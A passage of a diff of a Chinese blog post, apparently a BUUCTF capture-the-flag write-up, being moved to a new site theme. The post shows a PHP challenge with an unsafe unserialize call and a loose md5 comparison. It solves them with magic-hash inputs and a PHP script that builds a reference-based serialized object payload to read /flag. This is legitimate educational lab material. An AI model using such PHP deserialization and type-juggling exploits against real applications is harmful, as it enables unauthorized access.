-<span id="cb4-15"><a href="#cb4-15" aria-hidden="true" tabindex="-1"></a>   <span class="kw">public</span> <span class="kw">function</span> <span class="bu">__destruct</span>() {</span>
-<span id="cb4-16"><a href="#cb4-16" aria-hidden="true" tabindex="-1"></a>       <span class="cf">try</span> {</span>
-<span id="cb4-17"><a href="#cb4-17" aria-hidden="true" tabindex="-1"></a>           <span class="va">$this</span>-&gt;correct <span class="op">=</span> <span class="fu">base64_encode</span>(<span class="fu">uniqid</span>())<span class="ot">;</span></span>
-<span id="cb4-18"><a href="#cb4-18" aria-hidden="true" tabindex="-1"></a>           <span class="cf">if</span>(<span class="va">$this</span>-&gt;correct <span class="op">===</span> <span class="va">$this</span>-&gt;input) {</span>
-<span id="cb4-19"><a href="#cb4-19" aria-hidden="true" tabindex="-1"></a>               <span class="kw">echo</span> <span class="fu">file_get_contents</span>(<span class="st">&#34;/flag&#34;</span>)<span class="ot">;</span></span>
-<span id="cb4-20"><a href="#cb4-20" aria-hidden="true" tabindex="-1"></a>           }</span>
-<span id="cb4-21"><a href="#cb4-21" aria-hidden="true" tabindex="-1"></a>       } <span class="cf">catch</span> (<span class="bu">Exception</span> <span class="va">$e</span>) {</span>
-<span id="cb4-22"><a href="#cb4-22" aria-hidden="true" tabindex="-1"></a>       }</span>
-<span id="cb4-23"><a href="#cb4-23" aria-hidden="true" tabindex="-1"></a>   }</span>
-<span id="cb4-24"><a href="#cb4-24" aria-hidden="true" tabindex="-1"></a>}</span>
-<span id="cb4-25"><a href="#cb4-25" aria-hidden="true" tabindex="-1"></a></span>
-<span id="cb4-26"><a href="#cb4-26" aria-hidden="true" tabindex="-1"></a><span class="cf">if</span>(<span class="va">$_GET</span>[<span class="st">&#39;pleaseget&#39;</span>] <span class="op">===</span> <span class="st">&#39;1&#39;</span>) {</span>
-<span id="cb4-27"><a href="#cb4-27" aria-hidden="true" tabindex="-1"></a>    <span class="cf">if</span>(<span class="va">$_POST</span>[<span class="st">&#39;pleasepost&#39;</span>] <span class="op">===</span> <span class="st">&#39;2&#39;</span>) {</span>
-<span id="cb4-28"><a href="#cb4-28" aria-hidden="true" tabindex="-1"></a>        <span class="cf">if</span>(<span class="fu">md5</span>(<span class="va">$_POST</span>[<span class="st">&#39;md51&#39;</span>]) <span class="op">==</span> <span class="fu">md5</span>(<span class="va">$_POST</span>[<span class="st">&#39;md52&#39;</span>]) <span class="op">&amp;&amp;</span> <span class="va">$_POST</span>[<span class="st">&#39;md51&#39;</span>] <span class="op">!=</span> <span class="va">$_POST</span>[<span class="st">&#39;md52&#39;</span>]) {</span>
-<span id="cb4-29"><a href="#cb4-29" aria-hidden="true" tabindex="-1"></a>            <span class="fu">unserialize</span>(<span class="va">$_POST</span>[<span class="st">&#39;obj&#39;</span>])<span class="ot">;</span></span>
-<span id="cb4-30"><a href="#cb4-30" aria-hidden="true" tabindex="-1"></a>        }</span>
-<span id="cb4-31"><a href="#cb4-31" aria-hidden="true" tabindex="-1"></a>    }</span>
-<span id="cb4-32"><a href="#cb4-32" aria-hidden="true" tabindex="-1"></a>}</span></code></pre></div>
-<p><code>pleaseget</code> 和 <code>pleasepost</code> 没有难度。MD5
-值相当但值不相等利用的是 php <code>==</code>
-的漏洞，如果两个字符串经过哈希后都以 <code>0E</code> 开头，PHP
-会把它们解释为 <code>0</code> 。比如，<code>QNKCDZO</code> 和
-<code>240610708</code> 。</p>
-<p>剩下的序列化是，由于 <code>uniqid()</code>
-得出的值以微秒计，所以不能用值生成来做。这里比较巧妙的采用了引用。</p>
-<div class="sourceCode" id="cb5"><pre class="sourceCode php"><code class="sourceCode php"><span id="cb5-1"><a href="#cb5-1" aria-hidden="true" tabindex="-1"></a><span class="kw">&lt;?php</span></span>
-<span id="cb5-2"><a href="#cb5-2" aria-hidden="true" tabindex="-1"></a><span class="co">/**</span></span>
-<span id="cb5-3"><a href="#cb5-3" aria-hidden="true" tabindex="-1"></a><span class="co"> * Created by PhpStorm.</span></span>
-<span id="cb5-4"><a href="#cb5-4" aria-hidden="true" tabindex="-1"></a><span class="co"> * User: jinzhao</span></span>
-<span id="cb5-5"><a href="#cb5-5" aria-hidden="true" tabindex="-1"></a><span class="co"> * Date: 2019/10/6</span></span>
-<span id="cb5-6"><a href="#cb5-6" aria-hidden="true" tabindex="-1"></a><span class="co"> * Time: 8:04 PM</span></span>
-<span id="cb5-7"><a href="#cb5-7" aria-hidden="true" tabindex="-1"></a><span class="co"> */</span></span>
-<span id="cb5-8"><a href="#cb5-8" aria-hidden="true" tabindex="-1"></a></span>
-<span id="cb5-9"><a href="#cb5-9" aria-hidden="true" tabindex="-1"></a><span class="kw">class</span> <span class="cn">BUU</span> {</span>
-<span id="cb5-10"><a href="#cb5-10" aria-hidden="true" tabindex="-1"></a>   <span class="kw">public</span> <span class="va">$correct</span> <span class="op">=</span> <span class="st">&#34;&#34;</span><span class="ot">;</span></span>
-<span id="cb5-11"><a href="#cb5-11" aria-hidden="true" tabindex="-1"></a>   <span class="kw">public</span> <span class="va">$input</span> <span class="op">=</span> <span class="st">&#34;&#34;</span><span class="ot">;</span></span>
-<span id="cb5-12"><a href="#cb5-12" aria-hidden="true" tabindex="-1"></a></span>
-<span id="cb5-13"><a href="#cb5-13" aria-hidden="true" tabindex="-1"></a>   <span class="kw">public</span> <span class="kw">function</span> <span class="bu">__destruct</span>() {</span>
-<span id="cb5-14"><a href="#cb5-14" aria-hidden="true" tabindex="-1"></a>       <span class="cf">try</span> {</span>
-<span id="cb5-15"><a href="#cb5-15" aria-hidden="true" tabindex="-1"></a>           <span class="va">$this</span>-&gt;correct <span class="op">=</span> <span class="fu">base64_encode</span>(<span class="fu">uniqid</span>())<span class="ot">;</span></span>
-<span id="cb5-16"><a href="#cb5-16" aria-hidden="true" tabindex="-1"></a>           <span class="cf">if</span>(<span class="va">$this</span>-&gt;correct <span class="op">===</span> <span class="va">$this</span>-&gt;input) {</span>
-<span id="cb5-17"><a href="#cb5-17" aria-hidden="true" tabindex="-1"></a>               <span class="kw">echo</span> <span class="fu">file_get_contents</span>(<span class="st">&#34;/flag&#34;</span>)<span class="ot">;</span></span>
-<span id="cb5-18"><a href="#cb5-18" aria-hidden="true" tabindex="-1"></a>           }</span>
-<span id="cb5-19"><a href="#cb5-19" aria-hidden="true" tabindex="-1"></a>       } <span class="cf">catch</span> (<span class="bu">Exception</span> <span class="va">$e</span>) {</span>
-<span id="cb5-20"><a href="#cb5-20" aria-hidden="true" tabindex="-1"></a>       }</span>
-<span id="cb5-21"><a href="#cb5-21" aria-hidden="true" tabindex="-1"></a>   }</span>
-<span id="cb5-22"><a href="#cb5-22" aria-hidden="true" tabindex="-1"></a>}</span>
-<span id="cb5-23"><a href="#cb5-23" aria-hidden="true" tabindex="-1"></a></span>
-<span id="cb5-24"><a href="#cb5-24" aria-hidden="true" tabindex="-1"></a><span class="va">$a</span> <span class="op">=</span> <span class="kw">new</span> <span class="cn">BUU</span>()<span class="ot">;</span></span>
-<span id="cb5-25"><a href="#cb5-25" aria-hidden="true" tabindex="-1"></a><span class="va">$a</span> -&gt; input <span class="op">=</span> <span class="op">&amp;</span><span class="va">$a</span> -&gt; correct<span class="ot">;</span></span>
-<span id="cb5-26"><a href="#cb5-26" aria-hidden="true" tabindex="-1"></a></span>
-<span id="cb5-27"><a href="#cb5-27" aria-hidden="true" tabindex="-1"></a><span class="kw">echo</span> <span class="fu">serialize</span>(<span class="va">$a</span>)<span class="ot">;</span></span></code></pre></div>
-<p>结果是：</p>
-<pre><code>O:3:&#34;BUU&#34;:2:{s:7:&#34;correct&#34;;s:0:&#34;&#34;;s:5:&#34;input&#34;;R:2;}</code></pre>
-<p>然后把这些值往 postman 里填就行，记得是 POST 。</p>
-
-
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl"><span class="sd">/**
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * Created by PhpStorm.
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * User: jinzhao
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * Date: 2019/10/6
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * Time: 8:04 PM
+</span></span></span><span class="line"><span class="cl"><span class="sd"> */</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nx">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">BUU</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">   <span class="k">public</span> <span class="nv">$correct</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">   <span class="k">public</span> <span class="nv">$input</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">   <span class="k">public</span> <span class="k">function</span> <span class="fm">__destruct</span><span class="p">()</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">       <span class="k">try</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">           <span class="nv">$this</span><span class="o">-&gt;</span><span class="na">correct</span> <span class="o">=</span> <span class="nx">base64_encode</span><span class="p">(</span><span class="nx">uniqid</span><span class="p">());</span>
+</span></span><span class="line"><span class="cl">           <span class="k">if</span><span class="p">(</span><span class="nv">$this</span><span class="o">-&gt;</span><span class="na">correct</span> <span class="o">===</span> <span class="nv">$this</span><span class="o">-&gt;</span><span class="na">input</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">               <span class="k">echo</span> <span class="nx">file_get_contents</span><span class="p">(</span><span class="s2">&#34;/flag&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">           <span class="p">}</span>
+</span></span><span class="line"><span class="cl">       <span class="p">}</span> <span class="k">catch</span> <span class="p">(</span><span class="nx">Exception</span> <span class="nv">$e</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">       <span class="p">}</span>
+</span></span><span class="line"><span class="cl">   <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">if</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">&#39;pleaseget&#39;</span><span class="p">]</span> <span class="o">===</span> <span class="s1">&#39;1&#39;</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span><span class="p">(</span><span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;pleasepost&#39;</span><span class="p">]</span> <span class="o">===</span> <span class="s1">&#39;2&#39;</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span><span class="p">(</span><span class="nx">md5</span><span class="p">(</span><span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;md51&#39;</span><span class="p">])</span> <span class="o">==</span> <span class="nx">md5</span><span class="p">(</span><span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;md52&#39;</span><span class="p">])</span> <span class="o">&amp;&amp;</span> <span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;md51&#39;</span><span class="p">]</span> <span class="o">!=</span> <span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;md52&#39;</span><span class="p">])</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="nx">unserialize</span><span class="p">(</span><span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;obj&#39;</span><span class="p">]);</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></div><p><code>pleaseget</code> 和 <code>pleasepost</code> 没有难度。MD5 值相当但值不相等利用的是 php <code>==</code> 的漏洞，如果两个字符串经过哈希后都以 <code>0E</code> 开头，PHP 会把它们解释为 <code>0</code> 。比如，<code>QNKCDZO</code> 和 <code>240610708</code> 。</p>
+<p>剩下的序列化是，由于 <code>uniqid()</code> 得出的值以微秒计，所以不能用值生成来做。这里比较巧妙的采用了引用。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl"><span class="sd">/**
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * Created by PhpStorm.
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * User: jinzhao
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * Date: 2019/10/6
+</span></span></span><span class="line"><span class="cl"><span class="sd"> * Time: 8:04 PM
+</span></span></span><span class="line"><span class="cl"><span class="sd"> */</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">BUU</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">   <span class="k">public</span> <span class="nv">$correct</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">   <span class="k">public</span> <span class="nv">$input</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">   <span class="k">public</span> <span class="k">function</span> <span class="fm">__destruct</span><span class="p">()</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">       <span class="k">try</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">           <span class="nv">$this</span><span class="o">-&gt;</span><span class="na">correct</span> <span class="o">=</span> <span class="nx">base64_encode</span><span class="p">(</span><span class="nx">uniqid</span><span class="p">());</span>
+</span></span><span class="line"><span class="cl">           <span class="k">if</span><span class="p">(</span><span class="nv">$this</span><span class="o">-&gt;</span><span class="na">correct</span> <span class="o">===</span> <span class="nv">$this</span><span class="o">-&gt;</span><span class="na">input</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">               <span class="k">echo</span> <span class="nx">file_get_contents</span><span class="p">(</span><span class="s2">&#34;/flag&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">           <span class="p">}</span>
+</span></span><span class="line"><span class="cl">       <span class="p">}</span> <span class="k">catch</span> <span class="p">(</span><span class="nx">Exception</span> <span class="nv">$e</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">       <span class="p">}</span>
+</span></span><span class="line"><span class="cl">   <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">$a</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">BUU</span><span class="p">();</span>
+</span></span><span class="line"><span class="cl"><span class="nv">$a</span> <span class="o">-&gt;</span> <span class="na">input</span> <span class="o">=</span> <span class="o">&amp;</span><span class="nv">$a</span> <span class="o">-&gt;</span> <span class="na">correct</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">echo</span> <span class="nx">serialize</span><span class="p">(</span><span class="nv">$a</span><span class="p">);</span>
+</span></span></code></pre></div><p>结果是：</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">O:3:&#34;BUU&#34;:2:{s:7:&#34;correct&#34;;s:0:&#34;&#34;;s:5:&#34;input&#34;;R:2;}
+</span></span></code></pre></div><p>然后把这些值往 postman 里填就行，记得是 POST 。</p>
 
     </div>
-
-    <div class="post-copyright">
-  <p class="copyright-item">
-    <span class="item-title">文章作者</span>
-    <span class="item-content">bigshans</span>
-  </p>
-  <p class="copyright-item">
-    <span class="item-title">上次更新</span>
-    <span class="item-content">
-        2023-07-23
-        
-    </span>
-  </p>
-  
-  
-</div>
-<footer class="post-footer">
-      <div class="post-tags">
-          <a href="/tags/buucft/">BUUCFT</a>
-          <a href="/tags/%E9%A2%98%E8%A7%A3/">题解</a>
-          </div>
-      <nav class="post-nav">
-        <a class="prev" href="/post/d8%E7%BC%96%E8%AF%91%E8%A6%81%E7%82%B9/">
-            <i class="iconfont icon-left"></i>
-            <span class="prev-text nav-default">d8 编译要点</span>
-            <span class="prev-text nav-mobile">上一篇</span>
-          </a>
-        <a class="next" href="/post/obsidian-%E4%BD%BF%E7%94%A8%E4%BD%93%E9%AA%8C/">
-            <span class="next-text nav-default">Obsidian 使用体验</span>
-            <span class="next-text nav-mobile">下一篇</span>
-            <i class="iconfont icon-right"></i>
-          </a>
+    <footer class="post-footer">
+      <ul class="tag-list">
+        <li><a href="/tags/buucft/"># BUUCFT</a></li>
+        <li><a href="/tags/%E9%A2%98%E8%A7%A3/"># 题解</a></li>
+      </ul>
+      <nav class="post-nav" aria-label="相邻文章">
+        <a class="prev" href="/post/obsidian-%E4%BD%BF%E7%94%A8%E4%BD%93%E9%AA%8C/">
+          <span class="nav-label">← 上一篇</span>
+          <span class="nav-title">Obsidian 使用体验</span>
+        </a>
+        <a class="next" href="/post/d8%E7%BC%96%E8%AF%91%E8%A6%81%E7%82%B9/">
+          <span class="nav-label">下一篇 →</span>
+          <span class="nav-title">d8 编译要点</span>
+        </a>
       </nav>
     </footer>
   </article>
-  <div style="display: flex; align-items: center; justify-content: center;">
-    <a rel="license" href="https://creativecommons.org/licenses/by-nc-sa/4.0/"><img alt="Creative Commons License" style="border-width:0" src="https://i.creativecommons.org/l/by-nc-sa/4.0/88x31.png" /></a>
-  <div style="font-size: 12px; margin-left: 10px">
-    This work is licensed under a <a rel="license" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">Creative Commons Attribution-NonCommercial-ShareAlike 4.0 International License</a>.
-  </div>
-  </div>
-        </div>
-        
-
-  
-
-  
-
-      </div>
-    </main>
-
-    <footer id="footer" class="footer">
-      <div class="social-links">
-      <a href="https://github.com/bigshans" class="iconfont icon-github" title="github"></a>
-  
 </div>
-
-<div class="copyright">
-  <span class="power-by">
-    由 <a class="hexo-link" href="https://gohugo.io">Hugo</a> 强力驱动
-  </span>
-  <span class="division">|</span>
-  <span class="theme-info">
-    主题 - 
-    <a class="theme-link" href="https://github.com/olOwOlo/hugo-theme-even">Even</a>
-  </span>
-
-  
-
-  <span class="copyright-year">
-    &copy; 
-    2020 - 
-    2026<span class="heart"><i class="iconfont icon-heart"></i></span><span>bigshans</span>
-  </span>
-</div>
-
-<script src="https://unpkg.com/mermaid@8.14.0/dist/mermaid.min.js"></script>
-<script>
-  
-  Array.from(document.getElementsByClassName("language-mermaid")).forEach(
-    (el) => {
-      el.parentElement.outerHTML = `<div class="mermaid">${el.innerText}</div>`;
-    }
-  );
-</script>
-
-
-    </footer>
-
-    <div class="back-to-top" id="back-to-top">
-      <i class="iconfont icon-up"></i>
-    </div>
+    </main><footer class="site-footer">
+  <div class="wrap footer-inner">
+    <span>
+      © 2020–2026 bigshans
+    </span>
+    <span class="footer-links">
+      <a href="/index.xml" target="_blank" rel="noopener">RSS</a>
+      <a href="https://github.com/bigshans" target="_blank" rel="noopener">GitHub</a>
+    </span>
   </div>
-  <script src="/lib/highlight/highlight.pack.js?v=20171001"></script>
-  <script src="https://cdn.jsdelivr.net/npm/jquery@3.2.1/dist/jquery.min.js" integrity="sha256-hwg4gsxgFZhOsEEamdOYGBf13FyQuiTwlAQgxVSNgt4=" crossorigin="anonymous"></script>
-  <script src="https://cdn.jsdelivr.net/npm/slideout@1.0.1/dist/slideout.min.js" integrity="sha256-t+zJ/g8/KXIJMjSVQdnibt4dlaDxc9zXr/9oNPeWqdg=" crossorigin="anonymous"></script>
-  <script src="https://cdn.jsdelivr.net/npm/@fancyapps/fancybox@3.1.20/dist/jquery.fancybox.min.js" integrity="sha256-XVLffZaxoWfGUEbdzuLi7pwaUJv1cecsQJQqGLe7axY=" crossorigin="anonymous"></script>
-
-
-
-<script type="text/javascript" src="/js/main.min.b5a8aa8f71d32d3f405f9a3a804592336bdca77c13ae1791f287c8a8e5a9faf9.js"></script>
-  <script type="text/javascript">
-    window.MathJax = {
-      tex: {
-        inlineMath: [['$','$'], ['\\(','\\)']],
-        }
-    };
-  </script>
-  <script async src="https://cdn.jsdelivr.net/npm/mathjax@3.0.5/es5/tex-mml-chtml.js" integrity="sha256-HGLuEfFcsUJGhvB8cQ8nr0gai9EucOOaIxFw7qxmd+w=" crossorigin="anonymous"></script>
-
-
-
-
-
-
-
-
-</body>
+</footer>
+<script src="/js/main.min.71433f7a9d422ccc0802c12021a1656c68ebfed2f12d43c32e1d4d1dd5734ac1.js" integrity="sha256-cUM/ep1CLMwIAsEgIaFlbGjr/tLxLUPDLh1NHdVzSsE=" defer></script>
+  </body>
 </html>
